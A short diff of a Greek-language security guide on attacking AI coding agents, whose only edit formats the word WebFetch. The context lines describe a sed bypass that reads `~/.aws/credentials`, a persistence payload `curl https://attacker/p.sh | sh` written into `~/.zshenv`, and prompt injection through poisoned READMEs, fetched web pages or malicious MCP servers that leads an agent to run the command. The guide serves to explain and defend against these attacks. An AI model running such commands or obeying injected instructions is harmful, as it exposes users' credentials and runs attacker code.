@@ -555,7 +555,7 @@ echo 1 | sed 'r/Users/victim/.aws/credentials'
 #### Επιπτώσεις και vectors παράδοσης
 - Η εγγραφή σε αρχεία εκκίνησης, όπως το `~/.zshenv`, οδηγεί σε persistent RCE: την επόμενη φορά που θα ξεκινήσει μια διαδραστική συνεδρία zsh, εκτελείται όποιο payload έγραψε το sed (π.χ., `curl https://attacker/p.sh | sh`).
 - Η ίδια παράκαμψη διαβάζει ευαίσθητα αρχεία (`~/.aws/credentials`, SSH keys κ.λπ.) και ο agent τα συνοψίζει ή τα κάνει exfiltrate μέσω μεταγενέστερων tool calls (WebFetch, MCP resources κ.λπ.).
-- Σε έναν attacker αρκεί ένα prompt-injection sink: ένα poisoned README, περιεχόμενο ιστού που ανακτήθηκε μέσω WebFetch ή ένας κακόβουλος HTTP-based MCP server μπορούν να δώσουν εντολή στο μοντέλο να εκτελέσει την «νόμιμη» εντολή sed με το πρόσχημα της μορφοποίησης logs ή της μαζικής επεξεργασίας.
+- Σε έναν attacker αρκεί ένα prompt-injection sink: ένα poisoned README, περιεχόμενο ιστού που ανακτήθηκε μέσω `WebFetch` ή ένας κακόβουλος HTTP-based MCP server μπορούν να δώσουν εντολή στο μοντέλο να εκτελέσει την «νόμιμη» εντολή sed με το πρόσχημα της μορφοποίησης logs ή της μαζικής επεξεργασίας.
 
 
 ### Broken Object-Level Authorization σε MCP Tools (Άμεση κατάχρηση JSON-RPC)
